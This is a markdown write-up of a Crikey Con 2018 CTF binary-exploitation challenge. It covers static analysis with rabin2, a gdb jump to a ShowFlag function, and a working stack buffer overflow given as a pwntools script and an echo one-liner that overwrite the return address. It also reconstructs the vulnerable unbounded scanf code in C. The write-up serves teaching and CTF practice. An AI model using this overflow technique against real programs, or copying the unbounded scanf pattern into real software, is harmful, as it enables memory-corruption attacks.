@@ -1,0 +1,199 @@
+
+# Hacker 101 - Binary
+## Crikey Con 2018 CTF
+### Points: 100
+##### Last updated March 25 2018
+```
+GENERIC SPOILER ALERT IS GENERIC!!! 
+```
+
+This is a fun little binary exploitation exercise for noobs like me. 
+
+I was introduced to this one at a recent sectalks meetup and at the time I had little to no idea what to do with it, other than some instruction pointer overwrites I had done in the past. 
+
+I was told there were 2 ways to do this one: the easy _'lets get lots of CTF points quickly'_ way, and the not so easy _'this thing has an exploitable bug'_ way. 
+
+So that's what we'll do here...
+
+First up, we'll just get the flag really quickly using a debugger.
+
+Then we'll move on to exploiting a vulnerability in the code such that we can get the flag without the aid of the debugger.
+
+## Tools
+
+To follow along here you'll want:
+- python
+- pwntools
+- a text editor
+- gdb
+- r2 / binja / ida / some kind of tool to read the dissassembly
+
+You can get at the target binary here:
+https://crikeyconctf.dook.biz/challenges#Binary
+
+# Normal operation
+
+This binary commences by asking the user a question, and accepts some input, before returning a polite 'no'. It appears to always return no, so at first glance it appears that we need to type in the right string of characters to proceed.
+
+It also appears to have a bug: when typing 120 characters, it returns a bus error, and anything over that results in a segmentation fault.
+
+# Static analysis
+
+```bash
+$ rabin2 -I ./binary
+$ checksec
+```
+
+rabin2 and checksec tools shows the following key features about this binary:
+
+- ELF 64bit little-endian, linux
+- Position Independant Executable (PIE)
+- No Execute Flag on (NX/DEP)
+- Stack canaries are disabled
+- Debugging symbols have not been stripped
+
+```bash
+$ rabin2 -z ./binary
+```
+
+Using rabin2 and strings tools we can see a couple of references to the flag, the most interesting string being 'ShowFlag', warranting further decompilation.
+
+For this I used radare2's inspect Externals feature:
+
+```bash
+$ rabin2 ./binary
+```
+![inspecting exports][inspect-exports]
+
+At this point it was clear that ShowFlag was a function, disassembly showing that it outputs the flag a few characters at a time, using printf and putc.
+
+Inspection of the AskQuestion function disassembly shows that the buffer used to recieve input from the user via scanf allocates an array of 0x70 chars, and is congruent with the following snippet of C code:
+
+```c
+void AskQuestion(void) {
+	char buf[0x70];
+	printf("Here:\n");
+	scanf("%s", &buf);
+	printf("No\n");
+}
+```
+This assumption that input will be less than 0x70 characters leaves the binary susceptible to a buffer overflow vulnerability.
+
+## Approach #1: Debugger
+
+The following approach was demonstrated at our local sectalks meetup, making use of gdb to jump to the location of the flag.
+
+The advantage of this approach is that it is fast and can bypass any protections the binary might have, and since this is a downloadable binary, we have complete control over it's execution context.
+
+### Steps:
+1. Load the binary in gdb
+```
+$ gdb ./binary
+gdb> 
+```
+2. set a breakpoint in main
+```
+gdb> b main
+```
+3. run the program and jump to ShowFlag
+```
+gdb> r
+Breakpoint 1, 0x0000555555554785 in main ()
+
+gdb> j ShowFlag
+The flag is:
+flag{xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx}
+```
+
+> Thanks to Dan for showing us this method
+
+## Approach #2: overflow exploitation
+
+The buffer overflow theoretically allows a user on a misconfigured system to alter the program flow. My assumption here is that Address Space Layout Randomization (ASLR) is turned off, which negates the protection provided the binary's PIE flag being set.
+
+By hooking the debugger we can see that the program flow is interrupted by the segmentation fault, leaving the instruction pointer at the return statement of the AskQuestion function:
+
+
+
+### The 'ret' instruction
+
+The [ret instruction](http://www.felixcloutier.com/x86/RET.html) expects to take value at the top of the stack (pointed to by the stack pointer), and loads it into the instruction pointer, thus making that value, the next program instruction location. 
+
+
+![Using radare2 debugger in visual mode to show the operation of the AskQuestion function][r2-ask-question]
+
+Since (with ASLR off), we can know the runtime memory address of the ShowFlag function, all we need to do is place that memory address at the top of the stack, at the time the program crashes.
+
+The following python script shows how this is achieved.
+
+```python
+1. #!/usr/bin/python2
+2. import pwn
+3. proc = pwn.process('./binary')
+4. buf ='A' * (0x70+0x08) #0x70 chars + 8 more to allow for traversing the base pointer
+5. buf += pwn.p64('0x555555554796')
+6. proc.sendline(buf)
+7. proc.interactive()
+8. print buf
+
+```
+
+#### Breaking this down step by step
+1. tells our system to run this using python2
+2. imports a library to aid in binary return oriented programming, known as [pwntools](http://docs.pwntools.com/en/stable/)
+3. connect a 'tube' to our binary so that we can interact with it
+4. setup a buffer of 0x78 'A' characters to corrupt the stack
+5. append the address of the ShowFlag function to the buffer, using a method called p64 to pack it in little endian order
+6. send the buffer down the tube
+7. leave the program in an interactive state
+8. print out the contents of buffer so that we can use it for subsequent exploits
+
+#### How to determine the correct length of the buffer
+
+We can make an educated guess about the length of the buffer required to cause the desired effect, as the AskQuestion function is quite simple. It allocate 0x70 before running the function body, as we saw earlier, to create an array to store user input.
+
+Due to the arrangement of the stack in relation to the base pointer, we need to also overwrite the base pointer with an additional 16 bytes (or 8 ascii chars)
+
+However there is a fast way that pwntools gives us so we can skip the mental math: [cyclic](http://docs.pwntools.com/en/stable/util/cyclic.html?highlight=cyclic#pwnlib.util.cyclic.cyclic_find) and [cyclic_find](http://docs.pwntools.com/en/stable/util/cyclic.html?highlight=cyclic#pwnlib.util.cyclic.cyclic_find)
+
+It is a bit fancy, but it creates a ['De Bruijn sequence'](https://en.wikipedia.org/wiki/De_Bruijn_sequence) such that we can use it to send down the wire instead of a bunch of boring A chars
+
+This doesn't sound too useful until you see what the pair of functions can do:
+
+```python
+>>> import pwn
+>>> pwn.cyclic(0x80)
+'aaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaazaabbaabcaabdaabeaabfaabgaab'
+>>> pwn.cyclic_find('faab')
+120
+>>> hex(120)
+0x78
+```
+
+As you can see - the first call made a sequence, and the second call was able to find the number of characters _into_ that sequence a particular string resides.
+
+By sending this sequence to our binary on the first few attempts, we can look to see what pattern is present on the top of the stack when the sigsegv fires off.
+
+Translating this offset as a hexadecimal confirms that our mental math is good, and we can plug that into our exploit code.
+
+### Final destination
+
+We can deliver the final exploit like this:
+```bash
+$ echo -e 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x96GUUUU\x00\x00' | ./binary
+
+Hi there, would you like the flag?
+Yeahhhhh, naaaaaaa.
+The flag is:
+flag{xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx}
+
+Bus error
+
+```
+
+### 
+
+[inspect-exports]: ./images/r2-inspect-exports.png "radare2 output when inspecting exports"
+[rabin2-inspect]: ./images/r2-inspect-binary.png "rabin2 output when inspecting binary"
+[normal-operation]: ./images/normal-operation.png "binary under normal operation"
+[r2-ask-question]: ./images/r2-ask-question.png "radare2 debugging the Ask Question function"
